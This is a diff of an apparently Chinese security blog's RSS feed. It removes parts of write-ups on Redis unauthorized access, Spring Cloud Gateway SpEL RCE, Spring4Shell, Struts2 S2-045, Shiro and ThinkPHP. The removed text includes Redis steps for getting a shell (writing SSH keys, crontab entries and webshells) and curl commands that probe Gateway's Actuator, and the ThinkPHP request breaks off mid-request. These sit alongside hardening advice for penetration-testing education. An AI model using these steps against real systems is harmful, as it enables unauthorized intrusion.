-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="properties"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-properties" data-lang="properties"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="na"&gt;nacos.core.auth.enabled&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="s"&gt;true&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="na"&gt;nacos.core.auth.caching.enabled&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="s"&gt;true&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="na"&gt;nacos.core.auth.server.identity.key&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="s"&gt;&amp;lt;随机串&amp;gt;&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="na"&gt;nacos.core.auth.server.identity.value&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="s"&gt;&amp;lt;随机串&amp;gt;&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="na"&gt;nacos.core.auth.plugin.nacos.token.secret.key&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="s"&gt;&amp;lt;base64 32 字节&amp;gt;&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;再加三条运维动作：控制台不暴露公网、&lt;code&gt;/nacos&lt;/code&gt; 走白名单、默认口令全改。2.x 还要同步改 gRPC 的鉴权开关，否则修了 HTTP 还是通的。&lt;/p&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088181/" &gt;用友 NC 常见入口&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088195/" &gt;Fastjson 反序列化&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088179/" &gt;ThinkPHP 5.x RCE&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088133/" &gt;Confluence-OGNL-RCE复&lt;/a&gt;&lt;/p&gt;</description></item><item><title>Redis 未授权：四种拿 shell 的方式与配置加固</title><link>https://www.souljian.cn/p/751088136/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088136/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;先用一条请求判死活，不猜：&lt;/p&gt;</description></item><item><title>Redis 未授权：四种拿 shell 的方式与配置加固</title><link>https://www.souljian.cn/p/751088136/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088136/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
 &lt;h2 id="为什么-6379-暴露就等于失守"&gt;为什么 6379 暴露就等于失守
-&lt;/h2&gt;&lt;p&gt;Redis 默认不设密码、默认监听所有网卡（老版本 &lt;code&gt;bind 0.0.0.0&lt;/code&gt;、&lt;code&gt;protected-mode no&lt;/code&gt;）。它支持写文件、支持执行 Lua、支持主从复制——这三件事叠加，就能从「能连上」走到「拿 shell」。&lt;/p&gt;
-&lt;p&gt;判法一条命令：&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;redis-cli -h target -p &lt;span class="m"&gt;6379&lt;/span&gt; ping&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;回 &lt;code&gt;PONG&lt;/code&gt; 就是裸的；回 &lt;code&gt;NOAUTH&lt;/code&gt; 说明设了密码。&lt;/p&gt;
-&lt;h2 id="四条拿-shell-的路"&gt;四条拿 shell 的路
-&lt;/h2&gt;&lt;table&gt;
-&lt;thead&gt;
-&lt;tr&gt;
-&lt;th&gt;方式&lt;/th&gt;
-&lt;th&gt;条件&lt;/th&gt;
-&lt;th&gt;说明&lt;/th&gt;
-&lt;/tr&gt;
-&lt;/thead&gt;
-&lt;tbody&gt;
-&lt;tr&gt;
-&lt;td&gt;写 SSH 公钥&lt;/td&gt;
-&lt;td&gt;目标有 SSH、root 允许密钥登录&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;config set dir /root/.ssh&lt;/code&gt;，&lt;code&gt;set x &amp;quot;ssh-rsa ...&amp;quot;&lt;/code&gt;，再 &lt;code&gt;save&lt;/code&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;写 crontab&lt;/td&gt;
-&lt;td&gt;有 cron、进程以 root 跑&lt;/td&gt;
-&lt;td&gt;写 &lt;code&gt;/var/spool/cron/root&lt;/code&gt;，等一分钟执行&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;写 webshell&lt;/td&gt;
-&lt;td&gt;知道 web 根目录且可写&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;config set dir /var/www/html&lt;/code&gt;，写 PHP 文件，&lt;code&gt;save&lt;/code&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;主从复制 RCE&lt;/td&gt;
-&lt;td&gt;4.x/5.x 且能出网&lt;/td&gt;
-&lt;td&gt;伪造 master，让目标加载恶意模块&lt;/td&gt;
-&lt;/tr&gt;
-&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;p&gt;实测里命中最多的是前两条；crontab 那条成功率取决于 cron 是否在跑、路径对不对。&lt;/p&gt;
-&lt;h2 id="加固五行"&gt;加固五行
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;bind 127.0.0.1 # 只监听本机，必须
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;requirepass &amp;lt;强口令&amp;gt; # 或用 ACL 建只读账号
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;protected-mode yes # 保持默认开启
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;rename-command FLUSHALL &amp;#34;&amp;#34; # 危险命令禁用
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;rename-command CONFIG &amp;#34;&amp;#34; # config 是写文件的核心，必须禁&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;再加两条运维动作：Redis 进程别用 root 跑；端口绝不暴露公网，需要跨机访问就走内网或 TLS 加认证。&lt;/p&gt;
-&lt;h2 id="常见误解"&gt;常见误解
-&lt;/h2&gt;&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;「内网 Redis 不用管」&lt;/strong&gt;：横向移动第一步就是扫 6379，内网恰恰是重灾区。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;「设了密码就安全」&lt;/strong&gt;：弱口令加上 &lt;code&gt;config&lt;/code&gt; 没禁，照样能写文件。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;「云上默认安全」&lt;/strong&gt;：云数据库默认不暴露，但自建 Redis 在 ECS 上放开 0.0.0.0/0 的情况非常常见。&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088164/" &gt;永恒之蓝漏洞复现&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088225/" &gt;FTP 笑脸后门&lt;/a&gt;&lt;/p&gt;</description></item><item><title>Shiro-rememberMe反序列化漏洞复现</title><link>https://www.souljian.cn/p/751088178/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088178/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
+&lt;/h2&gt;&lt;p&gt;Redis 默认不设密码、默认监听所有网卡（老版本 &lt;code&gt;bind 0.0.0.0&lt;/code&gt;、&lt;code&gt;protected-mode no&lt;/code&gt;）。它支持写文件、支持执行 Lua、支持主从复制——这三件事叠加，就能从「能连上」走到「拿 shell」。&lt;/p&gt;</description></item><item><title>Shiro-rememberMe反序列化漏洞复现</title><link>https://www.souljian.cn/p/751088178/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088178/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
 &lt;h2 id="一shiro-反序列化链"&gt;一、Shiro 反序列化链
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;① 发现 Shiro → ② 获取 AES 密钥 → ③ 构造 payload → ④ 加密 → ⑤ 发送 Cookie → ⑥ RCE&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="二漏洞信息"&gt;二、漏洞信息
@@ -387,8 +175,7 @@
 &lt;li&gt;&lt;strong&gt;JDK 版本限制&lt;/strong&gt;：高版本 JDK 对 JNDI 远程类加载有限制，走到这一步要换本地 gadget。&lt;/li&gt;
 &lt;/ol&gt;
 &lt;h2 id="五小结"&gt;五、小结
-&lt;/h2&gt;&lt;p&gt;Shiro rememberMe 是 Java 反序列化最经典的 RCE 漏洞。&lt;strong&gt;更换默认密钥 + 升级版本&lt;/strong&gt;是核心防御。&lt;/p&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088181/" &gt;用友 NC 常见入口&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088195/" &gt;Fastjson 反序列化&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088158/" &gt;WebLogic-CVE-2020-14&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088193/" &gt;Nacos 未授权&lt;/a&gt;&lt;/p&gt;</description></item><item><title>Spring Cloud Gateway SpEL RCE：版本、Actuator 与最小验证</title><link>https://www.souljian.cn/p/751088171/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088171/</guid><description>&lt;p&gt;&lt;strong&gt;文中命令仅用于自有环境或已获授权的系统，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
+&lt;/h2&gt;&lt;p&gt;Shiro rememberMe 是 Java 反序列化最经典的 RCE 漏洞。&lt;strong&gt;更换默认密钥 + 升级版本&lt;/strong&gt;是核心防御。&lt;/p&gt;</description></item><item><title>Spring Cloud Gateway SpEL RCE：版本、Actuator 与最小验证</title><link>https://www.souljian.cn/p/751088171/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088171/</guid><description>&lt;p&gt;&lt;strong&gt;文中命令仅用于自有环境或已获授权的系统，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
 &lt;h2 id="第一屏两个条件必须同时满足"&gt;第一屏：两个条件必须同时满足
 &lt;/h2&gt;&lt;table&gt;
 &lt;thead&gt;
@@ -412,42 +199,7 @@
 &lt;/tr&gt;
 &lt;/tbody&gt;
 &lt;/table&gt;
-&lt;p&gt;&lt;strong&gt;第二条是最容易被忽略的&lt;/strong&gt;：很多环境版本对，但 Actuator 没开，打不了，别以为是 payload 写错了。&lt;/p&gt;
-&lt;h2 id="最小验证只用无害表达式"&gt;最小验证（只用无害表达式）
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 1&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 1. 看路由列表能不能读&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 2&lt;/span&gt;&lt;span class="cl"&gt;curl -s https://target/actuator/gateway/routes
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 3&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 4&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 2. 添加一条带 SpEL 的路由（表达式只算一个常量，不执行命令）&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 5&lt;/span&gt;&lt;span class="cl"&gt;curl -s -X POST https://target/actuator/gateway/routes/hacktest &lt;span class="se"&gt;\
-&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 6&lt;/span&gt;&lt;span class="cl"&gt; -H &lt;span class="s2"&gt;&amp;#34;Content-Type: application/json&amp;#34;&lt;/span&gt; &lt;span class="se"&gt;\
-&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 7&lt;/span&gt;&lt;span class="cl"&gt; -d &lt;span class="s1"&gt;&amp;#39;{&amp;#34;predicate&amp;#34;:&amp;#34;Paths=/**&amp;#34;,&amp;#34;filters&amp;#34;:[{&amp;#34;name&amp;#34;:&amp;#34;AddResponseHeader&amp;#34;,&amp;#34;args&amp;#34;:{&amp;#34;name&amp;#34;:&amp;#34;X-Test&amp;#34;,&amp;#34;values&amp;#34;:[&amp;#34;#{2*3}&amp;#34;]}}],&amp;#34;uri&amp;#34;:&amp;#34;http://example.org&amp;#34;}&amp;#39;&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 8&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 9&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 3. 刷新让路由生效&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;10&lt;/span&gt;&lt;span class="cl"&gt;curl -s -X POST https://target/actuator/gateway/refresh
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;11&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;12&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 4. 访问刚才的路由，看响应头里是不是 6&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;13&lt;/span&gt;&lt;span class="cl"&gt;curl -sI https://target/hacktest&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;响应头 &lt;code&gt;X-Test: 6&lt;/code&gt; 出现，就证明 SpEL 被求值了 —— 这一步已经是&amp;quot;能执行表达式&amp;quot;的铁证，不需要再往下打命令。&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;验证完把路由删掉&lt;/strong&gt;：&lt;code&gt;DELETE /actuator/gateway/routes/hacktest&lt;/code&gt; 再 &lt;code&gt;refresh&lt;/code&gt;，别给客户留垃圾配置。&lt;/p&gt;
-&lt;h2 id="打不通怎么查"&gt;打不通怎么查
-&lt;/h2&gt;&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;/actuator/gateway/routes&lt;/code&gt; 回 404&lt;/strong&gt;：Actuator 端点没开，或路径被改，这条路结束。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;回 401/403&lt;/strong&gt;：Actuator 有鉴权，需要先拿凭据。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;POST 返回 201 但访问路由 404&lt;/strong&gt;：忘记 &lt;code&gt;refresh&lt;/code&gt;，或必须带 &lt;code&gt;spring.cloud.gateway.actuator.verbose.enabled=true&lt;/code&gt; 才会暴露路由操作。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;表达式没求值&lt;/strong&gt;：payload 里 &lt;code&gt;#{}&lt;/code&gt; 被 JSON 转义坏了，检查引号层级。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;回 500 带 SpEL 报错&lt;/strong&gt;：表达式语法对，但被沙箱/过滤器限制，换简单表达式先确认通道。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;版本高于边界&lt;/strong&gt;：3.0.7 / 3.1.1 已修，别硬打。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;h2 id="修复"&gt;修复
-&lt;/h2&gt;&lt;ul&gt;
-&lt;li&gt;升级到 &lt;strong&gt;3.1.1+ 或 3.0.7+&lt;/strong&gt;&lt;/li&gt;
-&lt;li&gt;不需要 Actuator 就 &lt;code&gt;management.endpoints.web.exposure.include=health&lt;/code&gt;，只留健康检查&lt;/li&gt;
-&lt;li&gt;Actuator 一律不暴露公网，加认证&lt;/li&gt;
-&lt;li&gt;网关层对 &lt;code&gt;/actuator/**&lt;/code&gt; 直接 403&lt;/li&gt;
-&lt;/ul&gt;
-&lt;h2 id="一条经验"&gt;一条经验
-&lt;/h2&gt;&lt;p&gt;这个漏洞的利用门槛低（一条 JSON 就能打），但&lt;strong&gt;触发面窄&lt;/strong&gt;（要求 Actuator 开）。所以资产梳理时，&amp;ldquo;Spring Cloud Gateway + Actuator 暴露&amp;quot;这两个特征同时出现，才值得优先看。&lt;/p&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/spring-family-overview/" &gt;Spring家族漏洞速览&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088170/" &gt;Spring4Shell-CVE-202&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088159/" &gt;Spring Boot Actuator&lt;/a&gt;&lt;/p&gt;</description></item><item><title>Spring4Shell-CVE-2022-22965复现</title><link>https://www.souljian.cn/p/751088170/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088170/</guid><description>&lt;p&gt;&lt;strong&gt;文中命令仅用于自有环境或已获授权的系统，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;第二条是最容易被忽略的&lt;/strong&gt;：很多环境版本对，但 Actuator 没开，打不了，别以为是 payload 写错了。&lt;/p&gt;</description></item><item><title>Spring4Shell-CVE-2022-22965复现</title><link>https://www.souljian.cn/p/751088170/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088170/</guid><description>&lt;p&gt;&lt;strong&gt;文中命令仅用于自有环境或已获授权的系统，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
 &lt;h2 id="一spring4shell-利用链"&gt;一、Spring4Shell 利用链
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;① 发现 Spring Boot → ② 确认版本/JDK/Tomcat → ③ class.module.classLoader 绑定链 → ④ 改写日志配置写入 JSP → ⑤ 访问触发 → ⑥ RCE&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="二漏洞信息"&gt;二、漏洞信息
@@ -470,8 +222,7 @@
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;或打官方补丁
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;WAF 拦截 ${ 表达式&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="五小结"&gt;五、小结
-&lt;/h2&gt;&lt;p&gt;Spring4Shell 是 Spring Framework 的远程代码执行漏洞。&lt;strong&gt;升级补丁&lt;/strong&gt;是唯一有效的防御手段。&lt;/p&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/spring-family-overview/" &gt;Spring家族漏洞速览&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088171/" &gt;Spring Cloud Gateway&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088159/" &gt;Spring Boot Actuator&lt;/a&gt;&lt;/p&gt;</description></item><item><title>Spring家族漏洞速览（SPEL/Spring4Shell/Actuator）</title><link>https://www.souljian.cn/p/spring-family-overview/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/spring-family-overview/</guid><description>&lt;h2 id="一spring-漏洞全景图"&gt;一、Spring 漏洞全景图
+&lt;/h2&gt;&lt;p&gt;Spring4Shell 是 Spring Framework 的远程代码执行漏洞。&lt;strong&gt;升级补丁&lt;/strong&gt;是唯一有效的防御手段。&lt;/p&gt;</description></item><item><title>Spring家族漏洞速览（SPEL/Spring4Shell/Actuator）</title><link>https://www.souljian.cn/p/spring-family-overview/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/spring-family-overview/</guid><description>&lt;h2 id="一spring-漏洞全景图"&gt;一、Spring 漏洞全景图
 &lt;/h2&gt;&lt;img src="https://www.souljian.cn/img/spring4shell-chain.svg" alt="Spring 漏洞全景：Actuator、Spring4Shell 与常见入口"&gt;
 &lt;h2 id="二高危漏洞速览表"&gt;二、高危漏洞速览表
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;漏洞名称 | CVE 编号 | CVSS | 影响版本 | 修复版本
@@ -500,8 +251,7 @@
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;7&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 使用 Trivy 扫描文件系统&lt;/span&gt;
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;8&lt;/span&gt;&lt;span class="cl"&gt;trivy fs /path/to/project&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="六小结"&gt;六、小结
-&lt;/h2&gt;&lt;p&gt;Spring 生态漏洞多且影响大，必须&lt;strong&gt;建立 CVE 追踪 + 自动升级机制&lt;/strong&gt;。推荐使用 Dependabot / Renovate 自动提 PR，结合 Trivy/Grype 在 CI 阶段拦截漏洞镜像。&lt;/p&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088159/" &gt;Spring Boot Actuator&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088171/" &gt;Spring Cloud Gateway&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088170/" &gt;Spring4Shell-CVE-202&lt;/a&gt;&lt;/p&gt;</description></item><item><title>Struts2-S2045漏洞复现</title><link>https://www.souljian.cn/p/751088140/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088140/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
+&lt;/h2&gt;&lt;p&gt;Spring 生态漏洞多且影响大，必须&lt;strong&gt;建立 CVE 追踪 + 自动升级机制&lt;/strong&gt;。推荐使用 Dependabot / Renovate 自动提 PR，结合 Trivy/Grype 在 CI 阶段拦截漏洞镜像。&lt;/p&gt;</description></item><item><title>Struts2-S2045漏洞复现</title><link>https://www.souljian.cn/p/751088140/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088140/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
 &lt;h2 id="一s2-045-利用链"&gt;一、S2-045 利用链
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;① 发现 Struts2 → ② 确认版本 → ③ Content-Type → ④ OGNL 执行 → ⑤ 反弹 Shell&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="二漏洞信息"&gt;二、漏洞信息
@@ -527,8 +277,7 @@
 &lt;li&gt;&lt;strong&gt;回显问题&lt;/strong&gt;：S2-045 本身不回显，验证要用带外请求先证明执行成功。&lt;/li&gt;
 &lt;/ol&gt;
 &lt;h2 id="五小结"&gt;五、小结
-&lt;/h2&gt;&lt;p&gt;S2-045 是 Struts2 最经典的远程代码执行漏洞之一。防御核心是&lt;strong&gt;升级框架版本 + WAF 防护&lt;/strong&gt;。&lt;/p&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088133/" &gt;Confluence-OGNL-RCE复&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088193/" &gt;Nacos 未授权&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088186/" &gt;Log4j2 复现&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088181/" &gt;用友 NC 常见入口&lt;/a&gt;&lt;/p&gt;</description></item><item><title>ThinkPHP 5.x RCE：版本边界、两条 payload 与排查</title><link>https://www.souljian.cn/p/751088179/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088179/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
+&lt;/h2&gt;&lt;p&gt;S2-045 是 Struts2 最经典的远程代码执行漏洞之一。防御核心是&lt;strong&gt;升级框架版本 + WAF 防护&lt;/strong&gt;。&lt;/p&gt;</description></item><item><title>ThinkPHP 5.x RCE：版本边界、两条 payload 与排查</title><link>https://www.souljian.cn/p/751088179/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088179/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
 &lt;h2 id="第一屏按版本分两条路"&gt;第一屏：按版本分两条路
 &lt;/h2&gt;&lt;table&gt;
 &lt;thead&gt;
@@ -554,35 +303,7 @@
 &lt;/tr&gt;
 &lt;/tbody&gt;
 &lt;/table&gt;
-&lt;p&gt;版本边界以官方修复 commit 为准，5.0.23 / 5.1.31 之后就堵住了，别把老 payload 往新版本上套。&lt;/p&gt;
-&lt;p&gt;先确认是 ThinkPHP：访问一个不存在的控制器，报错页里出现 &lt;code&gt;ThinkPHP&lt;/code&gt; 或 &lt;code&gt;_STORAGE&lt;/code&gt; 路径就是；&lt;code&gt;/index.php?s=/&lt;/code&gt; 类路由也是特征。&lt;/p&gt;
-&lt;h2 id="最小验证"&gt;最小验证
-&lt;/h2&gt;&lt;p&gt;5.0.x：&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="http"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-http" data-lang="http"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nf"&gt;POST&lt;/span&gt; &lt;span class="nn"&gt;/index.php?s=captcha&lt;/span&gt; &lt;span class="kr"&gt;HTTP&lt;/span&gt;&lt;span class="o"&gt;/&lt;/span&gt;&lt;span class="m"&gt;1.1&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="n"&gt;Content-Type&lt;/span&gt;&lt;span class="o"&gt;:&lt;/span&gt; &lt;span class="l"&gt;application/x-www-form-urlencoded&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;
